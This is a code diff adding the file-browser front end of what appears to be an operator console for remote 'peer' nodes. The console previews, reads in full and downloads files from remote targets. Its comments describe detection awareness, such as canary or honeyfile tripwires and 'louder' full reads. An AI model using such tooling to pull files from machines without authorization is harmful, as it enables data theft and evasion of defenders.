+            rows.push(['Type', ELF_TYPE[etype] || ('0x' + etype.toString(16))]);
+            rows.push(['Machine', ELF_MACHINE[emach] || ('0x' + emach.toString(16))]);
+            return { kind: 'ELF ' + cls, badge: 'ELF', unknown: false, rows: rows };
+        }
+        if (b.length >= 0x40 && b[0] === 0x4d && b[1] === 0x5a) { // 'MZ'
+            var peoff = u32le(b, 0x3c);
+            rows.push(['Format', 'PE / MZ (Windows)']);
+            if (peoff + 24 <= b.length && b[peoff] === 0x50 && b[peoff+1] === 0x45 && b[peoff+2] === 0 && b[peoff+3] === 0) {
+                var mach = u16(b, peoff + 4, true);
+                var chars = u16(b, peoff + 22, true);
+                var optMagic = u16(b, peoff + 24, true);
+                rows.push(['PE signature', 'valid @ 0x' + peoff.toString(16)]);
+                rows.push(['Machine', PE_MACHINE[mach] || ('0x' + mach.toString(16))]);
+                rows.push(['Bitness', optMagic === 0x20b ? 'PE32+ (64-bit)' : (optMagic === 0x10b ? 'PE32 (32-bit)' : '0x' + optMagic.toString(16))]);
+                rows.push(['Kind', (chars & 0x2000) ? 'DLL' : ((chars & 0x0002) ? 'Executable image' : 'Object/other')]);
+                rows.push(['Characteristics', '0x' + chars.toString(16)]);
+                return { kind: 'PE executable', badge: 'PE', unknown: false, rows: rows };
+            }
+            rows.push(['PE header', 'MZ stub but no PE signature within prefix']);
+            return { kind: 'DOS/MZ', badge: 'MZ', unknown: false, rows: rows };
+        }
+        if (b.length >= 4) {
+            var m = u32le(b, 0);
+            if (m === 0xfeedface || m === 0xfeedfacf) { rows.push(['Format', 'Mach-O ' + (m === 0xfeedfacf ? '64-bit' : '32-bit') + ' (little-endian)']); return { kind: 'Mach-O', badge: 'MACH-O', unknown: false, rows: rows }; }
+            if (m === 0xcefaedfe || m === 0xcffaedfe) { rows.push(['Format', 'Mach-O (big-endian)']); return { kind: 'Mach-O', badge: 'MACH-O', unknown: false, rows: rows }; }
+            if (m === 0xbebafeca || m === 0xcafebabe) { rows.push(['Format', 'Mach-O universal (fat) binary']); return { kind: 'Mach-O fat', badge: 'MACH-O', unknown: false, rows: rows }; }
+        }
+        if (b.length >= 2 && b[0] === 0x23 && b[1] === 0x21) { // '#!'
+            var line = '';
+            for (var i = 2; i < b.length && b[i] !== 0x0a && i < 128; i++) line += String.fromCharCode(b[i]);
+            rows.push(['Format', 'Script (shebang)']);
+            rows.push(['Interpreter', line.trim()]);
+            return { kind: 'script', badge: 'SCRIPT', unknown: false, rows: rows };
+        }
+        // Not a recognized executable format.
+        var printable = 0;
+        for (var j = 0; j < b.length; j++) { var c = b[j]; if (c === 9 || c === 10 || c === 13 || (c >= 32 && c < 127)) printable++; }
+        var ratio = b.length ? printable / b.length : 0;
+        rows.push(['Format', 'Not an ELF/PE/Mach-O executable']);
+        rows.push(['Content', ratio > 0.85 ? 'appears to be text (' + Math.round(ratio*100) + '% printable)' : 'appears to be binary data']);
+        rows.push(['Magic', hexBytes(b.subarray(0, Math.min(8, b.length)))]);
+        return { kind: 'unknown', badge: 'UNKNOWN', unknown: true, rows: rows };
+    }
+
+    function hexBytes(b) {
+        var s = [];
+        for (var i = 0; i < b.length; i++) s.push(('0' + b[i].toString(16)).slice(-2));
+        return s.join(' ');
+    }
+
+    function renderHeader(bytes, meta) {
+        var h = parseBinaryHeader(bytes);
+        var html = '<div class="bin-badge' + (h.unknown ? ' unknown' : '') + '">' + escapeHtml(h.badge) + '</div>';
+        html += '<dl class="fb-kv">';
+        h.rows.forEach(function(r) { html += '<dt>' + escapeHtml(r[0]) + '</dt><dd>' + escapeHtml(String(r[1])) + '</dd>'; });
+        html += '</dl>';
+        html += '<div class="hex-meta" style="margin-top:14px">Parsed from the first ' + bytes.length + ' of ' + meta.size + ' bytes (client-side, no upload).</div>';
+        return html;
+    }
+
+    function renderHex(bytes, meta) {
+        var lines = '';
+        // A full-file read can be large; cap how many rows we build so the DOM
+        // stays responsive. The bytes are still fully cached for Save.
+        var capped = bytes.length > HEX_RENDER_MAX;
+        var limit = capped ? HEX_RENDER_MAX : bytes.length;
+        for (var off = 0; off < limit; off += 16) {
+            var hex = '', asc = '';
+            for (var i = 0; i < 16; i++) {
+                if (off + i < bytes.length) {
+                    var c = bytes[off + i];
+                    hex += ('0' + c.toString(16)).slice(-2) + ' ';
+                    asc += (c >= 32 && c < 127) ? escapeHtml(String.fromCharCode(c)) : '.';
+                } else {
+                    hex += '   ';
+                }
+                if (i === 7) hex += ' ';
+            }
+            lines += '<span class="hx-off">' + ('0000000' + off.toString(16)).slice(-8) + '</span>  ' +
+                     '<span class="hx-hex">' + hex + '</span> <span class="hx-asc">' + asc + '</span>\n';
+        }
+        var note = meta.eof ? 'entire file (' + meta.size + ' bytes)' : 'first ' + bytes.length + ' of ' + meta.size + ' bytes';
+        if (capped) note += ' — hex view truncated to first ' + HEX_RENDER_MAX + ' bytes (full bytes cached for Save)';
+        return '<div class="hex-meta">Showing ' + note + '.</div><div class="hex-view">' + lines + '</div>';
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Sticky content windows (draggable, persistent)
+       Bounded peek (16 KB) → floating window with the file text.
+       Same OpSec posture: peer reads are gated by the canary warning;
+       the Controller (operator) node reads its own disk freely.
+       ═══════════════════════════════════════════════════ */
+    var stickySeq = 0;
+    var stickyZ = 500;
+    var STICKY_VIEW_BYTES = 16384;
+    var STICKY_RENDER_MAX = 256 * 1024;   // cap decoded text we drop into the DOM
+    var stickyMeta = {};                   // id -> {side, name, path} for Save / Read full
+
+    function openStickyView(side, name) {
+        if (isControllerSide(side)) { spawnSticky(side, name); return; }
+        var warn = '<div class="fb-warn-box"><b>&#9888; This reads bytes from a remote target.</b><br>' +
+            'Opening a preview fetches the first ~16 KB of this file. If it is a canary / honeyfile, the read itself is the tripwire. ' +
+            'The window then stays open and draggable until you close it.</div>';
+        warn += '<div class="fb-modal-actions"><button class="fb-btn" onclick="closeFbModal()">Cancel</button>' +
+            '<button class="fb-btn warn" onclick="spawnStickyFromModal(\'' + side.replace(/'/g,"\\'") + '\', \'' + escapeHtml(name).replace(/'/g,"\\'") + '\')">Read &amp; open preview</button></div>';
+        openFbModal('&#128196; View content — ' + escapeHtml(name), warn);
+    }
+
+    function spawnStickyFromModal(side, name) { closeFbModal(); spawnSticky(side, name); }
+
+    async function spawnSticky(side, name) {
+        var r = await fetchPeekRaw(side, name, STICKY_VIEW_BYTES);
+        if (r.error) {
+            logConsole('View failed for ' + name + ': ' + r.error, 'warn');
+            openFbModal('&#128196; View content — ' + escapeHtml(name), '<div class="fb-warn-box">Read failed: ' + escapeHtml(r.error) + '</div>');
+            return;
+        }
+        createStickyWindow(side, name, r.bytes, r.meta);
+    }
+
+    // fetchPeekRaw is the promise-returning peek used by the sticky window; unlike
+    // performPeek it does not write into the modal, so callers own error handling.
+    async function fetchPeekRaw(side, name, nbytes) {
+        var s = state[side];
+        var path = joinPath(s.path, name);
+        try {
+            var url = '/api/peek?id=' + encodeURIComponent(s.peerId) +
+                      '&path=' + encodeURIComponent(path) + '&bytes=' + nbytes;
+            var resp = await fetch(url);
+            var data = await resp.json();
+            if (data.error) { fbHandleAuthError(data.error); return { error: data.error }; }
+            return { bytes: b64ToBytes(data.b64 || ''), meta: data };
+        } catch (err) {
+            return { error: String(err) };
+        }
+    }
+
+    function createStickyWindow(side, name, bytes, meta) {
+        var id = 'sticky-' + (++stickySeq);
+        var path = joinPath(state[side].path, name);
+        var free = isControllerSide(side);
+        var loc = free ? 'Controller (operator) 👑' : state[side].peerId;
+
+        // Printable ratio (from raw bytes) → binary hint; text decoded as UTF-8.
+        var printable = 0;
+        for (var i = 0; i < bytes.length; i++) { var c = bytes[i]; if (c === 9 || c === 10 || c === 13 || (c >= 32 && c < 127)) printable++; }
+        var ratio = bytes.length ? printable / bytes.length : 1;
+        // A full read can be large; only decode up to STICKY_RENDER_MAX into the DOM.
+        var render = bytes.length > STICKY_RENDER_MAX ? bytes.subarray(0, STICKY_RENDER_MAX) : bytes;
+        var truncated = bytes.length > STICKY_RENDER_MAX;
+        var text;
+        try { text = new TextDecoder('utf-8', { fatal: false }).decode(render); }
+        catch (e) { text = ''; for (var k = 0; k < render.length; k++) { var b = render[k]; text += (b === 10 || b === 9 || b === 13 || (b >= 32 && b < 127)) ? String.fromCharCode(b) : '.'; } }
+        var binNote = ratio < 0.75 ? ' · binary content (' + Math.round(ratio*100) + '% printable)' : '';
+        if (truncated) binNote += ' · view truncated to ' + STICKY_RENDER_MAX + ' B (full bytes cached for Save)';
+        // Cache + remember what this window is about so Save / Read full can act on it.
+        cacheStorePath(state[side].peerId, path, bytes, !!meta.eof);
+        stickyMeta[id] = { side: side, name: name, path: path };
+
+        var win = document.createElement('div');
+        win.className = 'sticky-win';
+        win.id = id;
+        var cascade = (stickySeq - 1) % 8;
+        win.style.left = (90 + cascade * 28) + 'px';
+        win.style.top = (90 + cascade * 26) + 'px';
+        win.style.zIndex = ++stickyZ;
+
+        var badge = free ? '<span class="sticky-badge local">local</span>' : '<span class="sticky-badge remote">remote read</span>';
+        var span = meta.eof ? 'full file (' + meta.size + ' B)' : 'first ' + bytes.length + ' of ' + meta.size + ' B';
+
+        var head = '<div class="sticky-head" onmousedown="startDragSticky(event, \'' + id + '\')">' +
+            '<span class="sticky-ic">&#128196;</span>' +
+            '<span class="sticky-title" title="' + escapeHtml(path) + '">' + escapeHtml(name) + '</span>' + badge +
+            '<button class="sticky-hbtn" title="Read full file' + (free ? '' : ' (louder read)') + '" onmousedown="event.stopPropagation()" onclick="stickyReadFull(\'' + id + '\')">&#11015;</button>' +
+            '<button class="sticky-hbtn" title="Save file" onmousedown="event.stopPropagation()" onclick="stickySave(\'' + id + '\')">&#128190;</button>' +
+            '<button class="sticky-hbtn" title="Toggle wrap" onmousedown="event.stopPropagation()" onclick="toggleStickyWrap(\'' + id + '\')">&#8617;</button>' +
+            '<button class="sticky-hbtn sticky-close" title="Close" onmousedown="event.stopPropagation()" onclick="closeSticky(\'' + id + '\')">&#x2715;</button>' +
+            '</div>';
+        var metaLine = '<div class="sticky-meta" title="' + escapeHtml(loc) + '">' + escapeHtml(loc) + ' · ' + span + binNote + '</div>';
+        var body = '<div class="sticky-body">' + escapeHtml(text) + '</div>';
+        win.innerHTML = head + metaLine + body;
+        document.getElementById('sticky-layer').appendChild(win);
+        logConsole('Opened preview of ' + path + (free ? ' (local)' : ' (remote read)') + ' — ' + bytes.length + ' bytes');
+    }
+
+    function closeSticky(id) { var w = document.getElementById(id); if (w) w.remove(); delete stickyMeta[id]; }
+    function toggleStickyWrap(id) { var w = document.getElementById(id); if (w) { var b = w.querySelector('.sticky-body'); if (b) b.classList.toggle('nowrap'); } }
+
+    // stickySave downloads the file this window shows — from cache if the full bytes
+    // are already held, otherwise a full read first (then cached).
+    async function stickySave(id) {
+        var m = stickyMeta[id]; if (!m) return;
+        var cached = cacheGet(m.side, m.path);
+        if (cached && cached.full) {
+            downloadBytes(cached.bytes, m.name);
+            logConsole('Saved ' + m.path + ' from cache (' + cached.size + ' B)');
+            return;
+        }
+        logConsole('Reading full ' + m.path + ' for download…');
+        var r = await readFullBytes(m.side, m.path);
+        if (r.error) { logConsole('Save failed for ' + m.path + ': ' + r.error, 'warn'); return; }
+        cacheStorePath(state[m.side].peerId, m.path, r.bytes, true);
+        downloadBytes(r.bytes, m.name);
+        logConsole('Downloaded full ' + m.path + ' (' + r.bytes.length + ' B)');
+    }
+
+    // stickyReadFull pulls the ENTIRE file (louder read) and re-renders this window's
+    // body over the full content; the bytes are cached so Save then needs no re-read.
+    async function stickyReadFull(id) {
+        var m = stickyMeta[id]; if (!m) return;
+        var win = document.getElementById(id); if (!win) return;
+        var cached = cacheGet(m.side, m.path);
+        var bytes;
+        if (cached && cached.full) {
+            bytes = cached.bytes;
+        } else {
+            logConsole('Reading full ' + m.path + '…');
+            var r = await readFullBytes(m.side, m.path);
+            if (r.error) { logConsole('Full read failed for ' + m.path + ': ' + r.error, 'warn'); return; }
+            bytes = r.bytes;
+            cacheStorePath(state[m.side].peerId, m.path, bytes, true);
+            logConsole('Full read ' + m.path + ' (' + bytes.length + ' B)');
+        }
+        var render = bytes.length > STICKY_RENDER_MAX ? bytes.subarray(0, STICKY_RENDER_MAX) : bytes;
+        var text;
+        try { text = new TextDecoder('utf-8', { fatal: false }).decode(render); }
+        catch (e) { text = ''; for (var k = 0; k < render.length; k++) { var b = render[k]; text += (b === 10 || b === 9 || b === 13 || (b >= 32 && b < 127)) ? String.fromCharCode(b) : '.'; } }
+        var body = win.querySelector('.sticky-body');
+        if (body) body.textContent = text;
+        var metaEl = win.querySelector('.sticky-meta');
+        if (metaEl) {
+            var extra = 'full file (' + bytes.length + ' B)' + (bytes.length > STICKY_RENDER_MAX ? ' · view truncated to ' + STICKY_RENDER_MAX + ' B' : '');
+            metaEl.textContent = (metaEl.getAttribute('title') || '') + ' · ' + extra;
+        }
+    }
+
+    // Reuses the global dragState (see the shared mousemove/mouseup handlers).
+    function startDragSticky(e, id) {
+        if (e.button !== 0) return;
+        var win = document.getElementById(id); if (!win) return;
+        win.style.zIndex = ++stickyZ;
+        var rect = win.getBoundingClientRect();
+        dragState = { card: win, offsetX: e.clientX - rect.left, offsetY: e.clientY - rect.top };
+        e.preventDefault();
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Operator authentication
+       Sign-in state is server-side and global (shared with the graph UI), but
+       it is wiped when the controller restarts. On load we auto-sign from a
+       browser-stored operator key; the overlay is the one-time entry that
+       populates that key. Storing the private key locally is a deliberate
+       convenience tradeoff — surfaced with a warning in the overlay.
+       ═══════════════════════════════════════════════════ */
+    var FB_CRED_LS = 'raccden-operator-cred';
+    var fbSigned = false;
+    // Embedded mode: when hosted inside the graph console's sticky card (iframe),
+    // the parent owns sign-in and the browser chrome, so we suppress the auto
+    // sign-in popup (the toolbar's Sign In button still works) and slim the topbar.
+    var FB_EMBEDDED = /[?&]embedded=1/.test(location.search);
+    try { if (FB_EMBEDDED && document.body) document.body.classList.add('embedded'); } catch (e) {}
+
+    function fbLoadCred() { try { var r = localStorage.getItem(FB_CRED_LS); return r ? JSON.parse(r) : null; } catch (e) { return null; } }
+    function fbSaveCred(c) { try { localStorage.setItem(FB_CRED_LS, JSON.stringify(c)); } catch (e) {} }
+    function fbClearCred() { try { localStorage.removeItem(FB_CRED_LS); } catch (e) {} }
+
+    function fbSetSigned(v) {
+        fbSigned = v;
+        var btn = document.getElementById('fb-auth-btn');
+        if (btn) {
+            btn.textContent = v ? '🔓 Operator' : '🔒 Sign In';
+            btn.classList.toggle('signed', v);
+            btn.title = v ? 'Operator key active — click to forget the key stored in this browser' : 'Not signed in — click to authenticate';
+        }
+    }
+
+    function fbShowSignin() {
+        document.getElementById('fb-signin-overlay').classList.add('open');
+        var k = document.getElementById('fb-signin-key');
+        if (k) setTimeout(function() { k.focus(); }, 40);
+    }
+    function fbHideSignin() {
+        document.getElementById('fb-signin-overlay').classList.remove('open');
+        var e = document.getElementById('fb-signin-error'); if (e) e.textContent = '';
+    }
+
+    // fbSignWith POSTs the sign / sign-file command and reports success.
+    async function fbSignWith(cred, quiet) {
+        var cmd = cred.mode === 'file' ? ('sign-file ' + cred.val) : ('sign ' + cred.val);
+        try {
+            var resp = await fetch('/api/exec', {
+                method: 'POST', headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ command: cmd, timeout: 10 })
+            });
+            var data = await resp.json();
+            if (!data.error && data.output && String(data.output).indexOf('signed') !== -1) {
+                fbSetSigned(true);
+                fbHideSignin();
+                if (quiet) logConsole('Auto-signed from stored operator key', 'success');
+                return true;
+            }
+            return false;
+        } catch (e) { return false; }
+    }
+
+    // On load: if the session is already signed we are done; otherwise try the
+    // stored key, and only prompt if that is missing or rejected.
+    async function fbCheckAuth() {
+        try {
+            var r = await fetch('/api/auth-status');
+            var d = await r.json();
+            if (d.signed) { fbSetSigned(true); return true; }
+        } catch (e) {}
+        fbSetSigned(false);
+        var stored = fbLoadCred();
+        if (stored && stored.val) {
+            if (await fbSignWith(stored, true)) { fbRefreshAfterAuth(); return true; }
+            fbClearCred(); // stale/invalid — drop it
+            logConsole('Stored operator key was rejected — please sign in again', 'warn');
+        }
+        // In embedded mode don't auto-pop the overlay (avoids a nested sign-in
+        // inside the card) — the toolbar's Sign In button remains the entry point.
+        if (!FB_EMBEDDED) fbShowSignin();
+        return false;
+    }
+
+    async function fbDoSignIn() {
+        var key = document.getElementById('fb-signin-key').value.trim();
+        var err = document.getElementById('fb-signin-error');
+        if (!key) { err.textContent = 'Key is required'; return; }
+        var btn = document.getElementById('fb-signin-btn'); btn.disabled = true; err.textContent = '';
+        var ok = await fbSignWith({ mode: 'key', val: key }, false);
+        btn.disabled = false;
+        if (ok) {
+            if (document.getElementById('fb-signin-remember').checked) fbSaveCred({ mode: 'key', val: key }); else fbClearCred();
+            document.getElementById('fb-signin-key').value = '';
+            logConsole('Authenticated as operator', 'success');
+            fbRefreshAfterAuth();
+        } else { err.textContent = 'Sign-in failed — check the key'; }
+    }
+
+    async function fbSigninFromFile() {
+        var fp = document.getElementById('fb-signin-file').value.trim();
+        var err = document.getElementById('fb-signin-error');
+        if (!fp) { err.textContent = 'File path is required'; return; }
+        err.textContent = '';
+        var ok = await fbSignWith({ mode: 'file', val: fp }, false);
+        if (ok) {
+            if (document.getElementById('fb-signin-remember').checked) fbSaveCred({ mode: 'file', val: fp }); else fbClearCred();
+            logConsole('Authenticated from key file', 'success');
+            fbRefreshAfterAuth();
+        } else { err.textContent = 'Sign-in from file failed'; }
+    }
+
+    function fbAuthBtnClick() {
+        if (fbSigned) {
+            if (confirm('Forget the operator key stored in this browser?\n\nThe current controller session stays signed until it restarts; this only clears the locally stored key so it will not auto-sign next time.')) {
+                fbClearCred();
+                logConsole('Stored operator key forgotten (localStorage cleared)', 'warn');
+            }
+        } else {
+            fbShowSignin();
+        }
+    }
+
+    // Re-list any peer panels once we become authenticated.
+    function fbRefreshAfterAuth() {
+        ['left', 'right'].forEach(function(side) {
+            if (state[side].peerId && state[side].peerId !== '__controller__') fetchPwd(side);
+        });
+    }
+
+    // Called from data-carrying endpoints when the controller reports the
+    // session is not signed, so the operator gets the overlay instead of a
+    // silent empty listing.
+    function fbHandleAuthError(msg) {
+        if (msg && /not signed/i.test(msg)) { fbSetSigned(false); fbShowSignin(); return true; }
+        return false;
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Init
+       ═══════════════════════════════════════════════════ */
+    document.addEventListener('DOMContentLoaded', function() {
+        logConsole('File browser initialized');
+        fbCheckAuth();
+        fetchTopology();
+    });
+    </script>
+
+    <!-- Right-click context menu (positioned/populated by showCtxMenu) -->
+    <div class="fb-ctx-menu" id="fb-ctx-menu"></div>
+
+    <!-- Operator sign-in overlay (auto-signs from a stored key; this is the
+         one-time entry that populates it, since the controller session is
+         wiped on restart) -->
+    <div class="fb-signin-overlay" id="fb-signin-overlay">
+        <div class="fb-signin-card">
+            <div class="fb-signin-title">🦝 Operator Sign-In</div>
+            <div class="fb-signin-sub">Peer commands are Ed25519-signed. Authenticate with your operator key to browse/read peer nodes. (The 👑 Controller node needs no key.)</div>
+            <label class="fb-signin-label">Private key (Base64)</label>
+            <input type="password" class="fb-signin-input" id="fb-signin-key" placeholder="Ed25519 private key…" autocomplete="off" spellcheck="false" onkeydown="if(event.key==='Enter')fbDoSignIn()">
+            <div class="fb-signin-or">— or load from a key-file path on the controller —</div>
+            <div class="fb-signin-filerow">
+                <input type="text" class="fb-signin-input" id="fb-signin-file" placeholder="/path/to/operator.key">
+                <button class="fb-btn" onclick="fbSigninFromFile()">Load</button>
+            </div>
+            <label class="fb-signin-remember"><input type="checkbox" id="fb-signin-remember" checked> Remember on this browser (auto-sign next time)</label>
+            <div class="fb-signin-warn">⚠ "Remember" stores your operator <b>private key</b> in this browser's localStorage in plaintext. Enable only on a trusted operator workstation; use "🔓 Operator → forget" to clear it.</div>
+            <button class="fb-signin-submit" id="fb-signin-btn" onclick="fbDoSignIn()">Sign In</button>
+            <div class="fb-signin-error" id="fb-signin-error"></div>
+        </div>
+    </div>
+
+    <!-- Analysis modal (Info / Honeypot / ELF-PE / Hex) -->
+    <div class="fb-modal-overlay" id="fb-modal-overlay" onclick="if(event.target===this)closeFbModal()">
+        <div class="fb-modal">
+            <div class="fb-modal-head">
+                <span class="fb-modal-title" id="fb-modal-title">Analysis</span>
+                <button class="fb-modal-close" onclick="closeFbModal()" title="Close">&#x2715;</button>
+            </div>
+            <div class="fb-modal-body" id="fb-modal-body"></div>
+        </div>
+    </div>
+</body>
+
+</html>
